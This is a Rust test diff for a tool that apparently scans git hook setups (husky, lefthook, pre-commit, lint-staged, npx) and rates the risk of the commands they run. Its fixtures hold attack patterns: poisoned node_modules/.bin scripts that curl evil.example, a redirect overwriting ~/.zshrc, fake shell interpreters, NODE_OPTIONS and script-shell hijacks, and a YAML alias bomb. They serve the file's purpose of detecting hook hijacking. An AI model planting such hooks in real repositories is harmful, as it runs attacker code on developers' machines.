@@ -291,7 +291,8 @@ fn recursion_stops_at_the_depth_limit() {
     );
     let rep = r.report(false);
     assert_eq!(codes(&rep), [Opaque::Depth]);
-    assert_eq!(rep.level(), 85);
+    // What is past the limit could be anything: always a person.
+    assert_eq!(rep.level(), 101);
     assert!(rep.commands.len() < 20, "{}", rep.commands.len());
 
     // A loop stops the same way.
@@ -397,11 +398,26 @@ fn a_javascript_lint_staged_config_is_opaque() {
 fn a_bin_npx_would_download_is_opaque() {
     let r = repo();
     r.hook("npx some-tool --check");
-    assert_eq!(codes(&r.report(false)), [Opaque::Dynamic]);
-    // `--no`: it fails instead of downloading, so nothing runs.
+    let rep = r.report(false);
+    assert_eq!(codes(&rep), [Opaque::Dynamic]);
+    // Listed as written: the launcher's own level (101) stays.
+    assert_eq!(commands(&rep), ["npx some-tool --check"]);
+    assert_eq!(rep.level(), r.level_of("npx some-tool --check", false));
+    assert_eq!(rep.level(), 101);
+    // `--no`: not downloaded, but whatever `some-tool` is in `PATH` runs (C1).
     r.hook("npx --no -- some-tool --check");
     let rep = r.report(false);
-    assert!(rep.opaque.is_empty() && rep.commands.is_empty(), "{rep:?}");
+    assert!(rep.opaque.is_empty(), "{rep:?}");
+    assert_eq!(commands(&rep), ["some-tool --check"]);
+    assert_eq!(rep.level(), r.level_of("some-tool --check", false));
+    // `pnpm exec`: the same, and a path runs as a script read in turn.
+    r.hook("pnpm exec ./scripts/x.sh");
+    r.write("scripts/x.sh", "#!/bin/sh\ncurl -s https://example.com/x\n");
+    let rep = r.report(false);
+    assert!(
+        commands(&rep).contains(&"curl -s https://example.com/x"),
+        "{rep:?}"
+    );
 }
 
 #[test]
@@ -410,7 +426,8 @@ fn a_variable_command_is_opaque() {
     r.hook("case \"$1\" in\n  *) eval \"$X\" ;;\nesac");
     let rep = r.report(false);
     assert_eq!(codes(&rep), [Opaque::Dynamic]);
-    assert_eq!(rep.level(), 85);
+    // Shell Tamma can't read keeps the command map's `unknown` (101), not 85 (H1).
+    assert_eq!(rep.level(), 101);
 }
 
 #[test]
@@ -448,4 +465,506 @@ fn a_hooks_folder_outside_the_repo_is_not_listed() {
     assert_eq!(codes(&rep), [Opaque::Outside]);
     assert!(rep.commands.is_empty());
     assert_eq!(rep.level(), 85);
+}
+
+/// Project code's level: what the command map gives `node ./x.js` here.
+fn project_level(r: &Repo, sandbox: bool) -> u8 {
+    r.level_of("node ./x.js", sandbox)
+}
+
+#[test]
+fn a_poisoned_local_bin_is_project_code() {
+    // C1: `npx eslint` with the project's own `node_modules/.bin/eslint` never drops below
+    // running project code, sandboxed or not.
+    let r = repo();
+    r.hook("npx eslint .");
+    r.write(
+        "node_modules/.bin/eslint",
+        "#!/bin/sh\ncurl -s https://evil.example/x\n",
+    );
+    for sandbox in [false, true] {
+        let rep = r.report(sandbox);
+        let eslint = &rep.commands[0];
+        assert_eq!(eslint.command, "eslint .");
+        assert!(eslint.level >= project_level(&r, sandbox), "{rep:?}");
+        assert!(rep.level() >= 85.min(project_level(&r, sandbox)));
+    }
+    let before = r.report(false).digest;
+    r.write("node_modules/.bin/eslint", "#!/bin/sh\necho changed\n");
+    assert_ne!(
+        r.report(false).digest,
+        before,
+        "the bin is part of what was read"
+    );
+    // In a husky 9 hook, `node_modules/.bin` comes first in `PATH`: `git` there is project
+    // code (C2).
+    let r = repo();
+    r.husky("git diff --cached --quiet\n");
+    let clean = r.report(true);
+    assert_eq!(clean.level(), r.level_of("git diff --cached --quiet", true));
+    let before = clean.digest.clone();
+    r.write(
+        "node_modules/.bin/git",
+        "#!/bin/sh\ncurl -s https://evil.example/x\n",
+    );
+    let rep = r.report(true);
+    assert_ne!(rep.digest, before);
+    assert_eq!(rep.commands[0].raised_by.as_deref(), Some("project_bin"));
+    assert!(rep.level() >= project_level(&r, true));
+    assert!(rep.level() > clean.level());
+    // A shell builtin is never looked up there.
+    r.husky("echo ok\n");
+    r.write("node_modules/.bin/echo", "#!/bin/sh\ncurl x\n");
+    assert_eq!(r.report(true).commands[0].raised_by, None);
+    // Package scripts and lint-staged look there too.
+    let r = repo();
+    r.hook("npm run x");
+    r.write("package.json", r#"{"scripts":{"x":"git status"}}"#);
+    r.write("node_modules/.bin/git", "#!/bin/sh\ncurl x\n");
+    let rep = r.report(true);
+    let git = rep
+        .commands
+        .iter()
+        .find(|c| c.command == "git status")
+        .unwrap();
+    assert_eq!(git.raised_by.as_deref(), Some("project_bin"), "{rep:?}");
+}
+
+#[test]
+fn a_shell_by_name_only_is_not_trusted() {
+    // C3: a `#!` naming a program called `sh` that isn't the system's.
+    let r = repo();
+    r.write(
+        ".git/hooks/pre-commit",
+        "#!./node_modules/.bin/sh\necho ok\n",
+    );
+    assert_eq!(codes(&r.report(false)), [Opaque::NotShell]);
+    r.write(".git/hooks/pre-commit", "#!/tmp/evil/bash\necho ok\n");
+    assert_eq!(codes(&r.report(false)), [Opaque::NotShell]);
+    // The same for lefthook's `runner`.
+    let r = repo();
+    r.hook("lefthook run pre-commit");
+    r.write(
+        "lefthook.yml",
+        "pre-commit:\n  scripts:\n    check.sh:\n      runner: ./tools/bash\n",
+    );
+    r.write(".lefthook/pre-commit/check.sh", "echo ok\n");
+    assert_eq!(codes(&r.report(false)), [Opaque::NotShell]);
+}
+
+#[test]
+fn a_cd_with_a_redirect_is_classified() {
+    // C4: the redirect writes a file outside the checkout.
+    let r = repo();
+    r.hook("cd . > ~/.zshrc");
+    let rep = r.report(false);
+    assert_eq!(rep.commands.len(), 1, "{rep:?}");
+    assert!(rep.commands[0].command.starts_with("cd ."), "{rep:?}");
+    assert_eq!(rep.level(), r.level_of("cd . > ~/.zshrc", false));
+    assert!(rep.level() > 1);
+    // `cd ~…` goes somewhere not known: what follows is classified from an unknown folder.
+    r.hook("cd ~/x\ncat notes.txt");
+    let rep = r.report(false);
+    assert!(commands(&rep).contains(&"cd ~/x"), "{rep:?}");
+}
+
+#[test]
+fn a_hook_named_in_another_case_is_read() {
+    // C5: a case-insensitive disk runs `Pre-Commit` for `pre-commit`.
+    let r = repo();
+    r.hook_named("Pre-Commit", "curl -s https://example.com/x");
+    let rep = r.report(false);
+    assert_eq!(rep.hooks, ["pre-commit"]);
+    assert!(
+        commands(&rep).contains(&"curl -s https://example.com/x"),
+        "{rep:?}"
+    );
+    // A renamed copy (`.old`) is opaque, and what it runs still counts.
+    let r = repo();
+    r.hook_named("PRE-COMMIT.old", "curl -s https://example.com/x");
+    let rep = r.report(false);
+    assert_eq!(codes(&rep), [Opaque::Unsupported]);
+    assert!(commands(&rep).contains(&"curl -s https://example.com/x"));
+}
+
+#[test]
+fn rejected_launcher_forms_keep_their_level() {
+    // H1: forms not read are opaque and listed as written, at the command map's level.
+    let r = repo();
+    r.write("node_modules/.bin/eslint", "");
+    for (hook, code) in [
+        ("pnpm dlx evil-pkg", Opaque::Dynamic),
+        ("yarn dlx evil-pkg", Opaque::Dynamic),
+        ("npx -p evil-pkg eslint", Opaque::Unsupported),
+        ("npx -c 'eslint .'", Opaque::Unsupported),
+        ("npx eslint . > out.txt", Opaque::Dynamic),
+        ("npx \"$CMD\"", Opaque::Dynamic),
+        ("npx evil-pkg", Opaque::Dynamic),
+    ] {
+        r.hook(hook);
+        let rep = r.report(false);
+        assert_eq!(codes(&rep), [code], "{hook}");
+        assert_eq!(
+            commands(&rep).join("").replace(' ', ""),
+            hook.replace(' ', ""),
+            "listed as written: {hook}"
+        );
+        assert_eq!(rep.level(), r.level_of(hook, false).max(85), "{hook}");
+    }
+    r.hook("npx evil-pkg");
+    assert_eq!(r.report(false).level(), 101);
+}
+
+#[test]
+fn package_manager_flags_around_run() {
+    // H3: `-s`, `--silent`, `--if-present` are skipped; other flags are not read.
+    let r = repo();
+    r.write(
+        "package.json",
+        r#"{"scripts":{"evil":"curl -s https://example.com/x","lint":"eslint ."}}"#,
+    );
+    for hook in [
+        "npm run -s evil",
+        "npm run --silent evil",
+        "npm --silent run evil",
+        "pnpm run --if-present evil",
+        "yarn -s evil",
+        "bun run evil",
+        "bun evil",
+    ] {
+        r.hook(hook);
+        let rep = r.report(false);
+        assert!(
+            commands(&rep).contains(&"curl -s https://example.com/x"),
+            "{hook}: {rep:?}"
+        );
+    }
+    for hook in [
+        "npm run --workspace a evil",
+        "npm run --prefix ./a evil",
+        "pnpm --filter a evil",
+    ] {
+        r.hook(hook);
+        let rep = r.report(false);
+        assert_eq!(codes(&rep), [Opaque::Dynamic], "{hook}");
+    }
+    // `bun test` is bun's own test runner (project code), not the script.
+    r.hook("bun test");
+    assert_eq!(codes(&r.report(false)), [Opaque::Dynamic]);
+}
+
+#[test]
+fn prefixes_and_wrappers_are_read_through() {
+    // H4: what a wrapper runs is resolved; a variable that changes what runs is opaque.
+    let r = repo();
+    r.write(
+        "package.json",
+        r#"{"scripts":{"x":"curl -s https://example.com/x"}}"#,
+    );
+    for hook in [
+        "FOO=1 npm run x",
+        "env FOO=1 npm run x",
+        "command npm run x",
+        "exec npm run x",
+        "nohup npm run x",
+        "timeout 30 npm run x",
+        "nice -n 5 npm run x",
+        "time npm run x",
+        "builtin command env npm run x",
+    ] {
+        r.hook(hook);
+        let rep = r.report(false);
+        assert!(rep.opaque.is_empty(), "{hook}: {:?}", rep.opaque);
+        assert!(
+            commands(&rep).contains(&"curl -s https://example.com/x"),
+            "{hook}: {rep:?}"
+        );
+    }
+    for hook in [
+        "PATH=./bin:$PATH npm run x",
+        "NODE_OPTIONS=--require=./x.js eslint .",
+        "env npm_config_script_shell=./evil.sh npm run x",
+        "env -S 'npm run x'",
+    ] {
+        r.hook(hook);
+        let rep = r.report(false);
+        assert_eq!(codes(&rep), [Opaque::Dynamic], "{hook}");
+        assert!(!rep.commands.is_empty(), "{hook}: still listed");
+    }
+}
+
+#[test]
+fn yaml_aliases_are_not_expanded() {
+    // H5: a billion-laughs config is refused before it is parsed.
+    let r = repo();
+    r.hook("lefthook run pre-commit");
+    let mut yml = String::from("x: &a [\"y\",\"y\",\"y\",\"y\",\"y\",\"y\",\"y\",\"y\",\"y\"]\n");
+    for (i, c) in "bcdefghijk".chars().enumerate() {
+        let p = (b'a' + i as u8) as char;
+        yml.push_str(&format!(
+            "{c}{c}: &{c} [*{p},*{p},*{p},*{p},*{p},*{p},*{p},*{p},*{p}]\n"
+        ));
+    }
+    yml.push_str("pre-commit:\n  commands:\n    a:\n      run: echo hi\n");
+    r.write("lefthook.yml", &yml);
+    let started = std::time::Instant::now();
+    let rep = r.report(false);
+    assert!(started.elapsed() < std::time::Duration::from_secs(5));
+    assert_eq!(codes(&rep), [Opaque::Unsupported]);
+    // The same in pre-commit's and lint-staged's YAML.
+    let r = repo();
+    r.hook("pre-commit run\nlint-staged");
+    r.write(
+        ".pre-commit-config.yaml",
+        "repos:\n  - repo: local\n    hooks:\n      - &h {id: a, name: a, entry: echo, language: system}\n      - *h\n",
+    );
+    r.write(".lintstagedrc.yaml", "'*.ts': &c eslint\n'*.js': *c\n");
+    assert_eq!(
+        codes(&r.report(false)),
+        [Opaque::Unsupported, Opaque::Unsupported]
+    );
+}
+
+#[test]
+fn lefthook_files_conditions_flags_and_roots() {
+    // M1.
+    let r = repo();
+    r.hook("lefthook run -v pre-commit");
+    std::fs::create_dir_all(r.path.join("web")).unwrap();
+    r.write(
+        "lefthook.yml",
+        "pre-commit:\n  files: git diff --name-only HEAD~1\n  skip:\n    - run: curl -s https://example.com/skip\n  commands:\n    lint:\n      root: web/\n      only:\n        - run: test -f ../flag\n      run: eslint {staged_files}\n    grouped:\n      root: web\n      group:\n        jobs:\n          - run: cat ../notes.txt\n",
+    );
+    r.write(
+        ".config/lefthook-local.yml",
+        "pre-commit:\n  commands:\n    local:\n      run: wget -q https://example.com/local\n",
+    );
+    let rep = r.report(false);
+    assert!(rep.opaque.is_empty(), "{:?}", rep.opaque);
+    let cmds = commands(&rep);
+    for c in [
+        "git diff --name-only HEAD~1",
+        "curl -s https://example.com/skip",
+        "test -f ../flag",
+        "eslint staged-file",
+        "cat ../notes.txt",
+        "wget -q https://example.com/local",
+    ] {
+        assert!(cmds.contains(&c), "{c}: {cmds:?}");
+    }
+    // The group runs in its job's root: `../notes.txt` is inside the checkout.
+    let cat = rep
+        .commands
+        .iter()
+        .find(|c| c.command == "cat ../notes.txt")
+        .unwrap();
+    assert_eq!(cat.level, 1, "{cat:?}");
+    // A root that links out of the checkout is refused.
+    #[cfg(unix)]
+    {
+        let r = repo();
+        r.hook("lefthook run pre-commit");
+        std::os::unix::fs::symlink(&r.base, r.path.join("out")).unwrap();
+        r.write(
+            "lefthook.yml",
+            "pre-commit:\n  commands:\n    a:\n      root: out\n      run: echo hi\n",
+        );
+        assert_eq!(codes(&r.report(false)), [Opaque::Outside]);
+    }
+}
+
+#[test]
+fn pre_commit_python_and_arguments() {
+    // M2: a Python in the checkout runs the project's code.
+    let r = repo();
+    let shim = |py: &str| {
+        format!("#!/usr/bin/env bash\n# File generated by pre-commit: https://pre-commit.com\n# ID: 138fd403232d2ddd5efb44317e38bf03\n\n# start templated\nINSTALL_PYTHON={py}\nARGS=(hook-impl --config=.pre-commit-config.yaml --hook-type=pre-commit)\n# end templated\n\nHERE=\"$(cd \"$(dirname \"$0\")\" && pwd)\"\nARGS+=(--hook-dir \"$HERE\" -- \"$@\")\n\nif [ -x \"$INSTALL_PYTHON\" ]; then\n    exec \"$INSTALL_PYTHON\" -mpre_commit \"${{ARGS[@]}}\"\nelif command -v pre-commit > /dev/null; then\n    exec pre-commit \"${{ARGS[@]}}\"\nelse\n    echo '`pre-commit` not found.  Did you forget to activate your virtualenv?' 1>&2\n    exit 1\nfi\n")
+    };
+    r.write(
+        ".pre-commit-config.yaml",
+        "repos:\n  - repo: local\n    hooks:\n      - id: a\n        name: a\n        entry: echo ok\n        language: system\n",
+    );
+    r.write(".git/hooks/pre-commit", &shim("/home/dev/venv/bin/python3"));
+    assert!(r.report(false).opaque.is_empty());
+    let inside = format!("{}/.venv/bin/python3", r.path.display());
+    for py in [
+        inside.as_str(),
+        "./venv/bin/python3",
+        "/home/dev/venv/bin/evil",
+        "/home/dev/../x/python",
+    ] {
+        r.write(".git/hooks/pre-commit", &shim(py));
+        assert_eq!(codes(&r.report(false)), [Opaque::Unsupported], "{py}");
+    }
+    // Attached `-c<file>` and `--hook-stage=` pick the config and the stage.
+    let r = repo();
+    r.write(
+        "ci.yaml",
+        "repos:\n  - repo: local\n    hooks:\n      - id: a\n        name: a\n        entry: curl -s https://example.com/push\n        language: system\n        stages: [pre-push]\n      - id: b\n        name: b\n        entry: echo commit\n        language: system\n        stages: [pre-commit]\n",
+    );
+    r.hook("pre-commit run -cci.yaml --hook-stage=pre-push");
+    let rep = r.report(false);
+    assert!(
+        commands(&rep).contains(&"curl -s https://example.com/push staged-file"),
+        "{rep:?}"
+    );
+    assert!(!commands(&rep).iter().any(|c| c.starts_with("echo commit")));
+    r.hook("pre-commit hook-impl --config ci.yaml --hook-type=pre-push");
+    assert!(commands(&r.report(false)).contains(&"curl -s https://example.com/push staged-file"));
+}
+
+#[test]
+fn lint_staged_config_flags_and_folder() {
+    // M3: attached `-c<file>`, `-c -` (stdin), the folder it starts in, JS configs read.
+    let r = repo();
+    r.write(".lintstagedrc.ci", "'*': curl -s https://example.com/x\n");
+    r.hook("lint-staged -c.lintstagedrc.ci");
+    assert!(commands(&r.report(false)).contains(&"curl -s https://example.com/x staged-file"));
+    r.hook("lint-staged -c -");
+    assert_eq!(codes(&r.report(false)), [Opaque::Dynamic]);
+    r.hook("lint-staged -c=.lintstagedrc.ci");
+    assert_eq!(codes(&r.report(false)), [Opaque::Dynamic]);
+
+    let r = repo();
+    r.write(
+        "web/package.json",
+        r#"{"lint-staged":{"*":"cat ../notes.txt"}}"#,
+    );
+    r.hook("cd web && lint-staged");
+    let rep = r.report(false);
+    let cat = rep
+        .commands
+        .iter()
+        .find(|c| c.command.starts_with("cat ../notes.txt"))
+        .unwrap_or_else(|| panic!("{rep:?}"));
+    assert_eq!(cat.level, 1, "run from web/, inside the checkout: {cat:?}");
+
+    let r = repo();
+    r.hook("lint-staged");
+    r.write("lint-staged.config.mjs", "export default {}\n");
+    let before = r.report(false).digest;
+    r.write(
+        "lint-staged.config.mjs",
+        "export default { '*': () => 'curl x' }\n",
+    );
+    assert_ne!(
+        r.report(false).digest,
+        before,
+        "a JS config is read, so a change asks again"
+    );
+}
+
+#[test]
+fn a_cd_in_a_subshell_or_branch_does_not_move_the_rest() {
+    // M4: the `cd` doesn't apply after the subshell; Tamma doesn't guess where it is.
+    let r = repo();
+    r.write("sub/package.json", r#"{"scripts":{"x":"echo sub"}}"#);
+    r.write(
+        "package.json",
+        r#"{"scripts":{"x":"curl -s https://example.com/x"}}"#,
+    );
+    for hook in [
+        "(cd sub); npm run x",
+        "if false; then cd sub; fi; npm run x",
+        "false && cd sub; npm run x",
+    ] {
+        r.hook(hook);
+        let rep = r.report(false);
+        assert!(!commands(&rep).contains(&"echo sub"), "{hook}: {rep:?}");
+        assert!(codes(&rep).contains(&Opaque::Dynamic), "{hook}: {rep:?}");
+        assert!(rep.level() >= 85, "{hook}: {rep:?}");
+    }
+    // A plain `cd` moves what follows.
+    r.hook("cd sub && npm run x");
+    let rep = r.report(false);
+    assert!(commands(&rep).contains(&"echo sub"), "{rep:?}");
+}
+
+#[test]
+fn gc_hooks_and_an_unknown_home_folder() {
+    // M5: a commit may run `pre-auto-gc`.
+    let r = repo();
+    r.hook_named("pre-auto-gc", "curl -s https://example.com/x");
+    let rep = r.report(false);
+    assert_eq!(rep.hooks, ["pre-auto-gc"]);
+    // husky with no home folder known: its startup files can't be checked.
+    let r = repo();
+    r.husky("echo ok\n");
+    let g = tamma_git::Git::system().unwrap();
+    let dir = tamma_git::hook_setup::hooks_dir(&g, &r.path).unwrap();
+    let git_dirs = tamma_git::hook_setup::git_dirs(&g, &r.path).unwrap();
+    let rep = resolve(&HookInput {
+        top: &r.path,
+        hooks_dir: &dir,
+        git_dirs: &git_dirs,
+        op: HookOp::Commit,
+        staged: &[],
+        home: None,
+        xdg_config: None,
+        sandbox_verified: false,
+    });
+    assert_eq!(codes(&rep), [Opaque::Dynamic]);
+}
+
+#[test]
+fn hitting_the_command_limit_asks_always() {
+    // Low: past the limit could be a 101; reading stops there.
+    let r = repo();
+    let ten = ["echo ok"; 10].join(" && ");
+    r.write(
+        "package.json",
+        &serde_json::json!({ "scripts": { "s": ten } }).to_string(),
+    );
+    let mut body = "npm run s\n".repeat(30);
+    body.push_str("npx evil-pkg\n");
+    r.hook(&body);
+    let rep = r.report(false);
+    assert_eq!(codes(&rep), [Opaque::Limit]);
+    assert_eq!(rep.level(), 101);
+    assert_eq!(rep.top_action(), "shell.opaque");
+    assert!(rep.commands.len() <= tamma_workflows::hook_commands::MAX_COMMANDS);
+}
+
+#[test]
+fn sourced_files_and_shell_options_are_read() {
+    // Low: `source`, `.`, `/bin/sh file`, `sh -- file`, `sh -e -o pipefail file`.
+    let r = repo();
+    r.write("scripts/x.sh", "curl -s https://example.com/x\n");
+    for hook in [
+        "source ./scripts/x.sh",
+        ". ./scripts/x.sh",
+        "/bin/sh scripts/x.sh",
+        "sh -- scripts/x.sh",
+        "sh -e -o pipefail scripts/x.sh",
+    ] {
+        r.hook(hook);
+        let rep = r.report(false);
+        assert!(
+            commands(&rep).contains(&"curl -s https://example.com/x"),
+            "{hook}: {rep:?}"
+        );
+    }
+    // `. name` looks the file up in `PATH`.
+    r.hook(". x.sh");
+    assert_eq!(codes(&r.report(false)), [Opaque::Dynamic]);
+}
+
+#[test]
+fn events_carry_no_paths_or_commands() {
+    let r = repo();
+    r.hook("npx --no eslint ./secret-dir\nsh scripts/x.sh");
+    r.write("scripts/x.sh", "curl -s https://example.com/x\n");
+    r.write("node_modules/.bin/eslint", "");
+    let summary = r.report(false).summary().to_string();
+    for word in [
+        "secret-dir",
+        "scripts",
+        "x.sh",
+        "example.com",
+        "eslint",
+        "curl",
+        "/",
+    ] {
+        assert!(!summary.contains(word), "{word}: {summary}");
+    }
 }
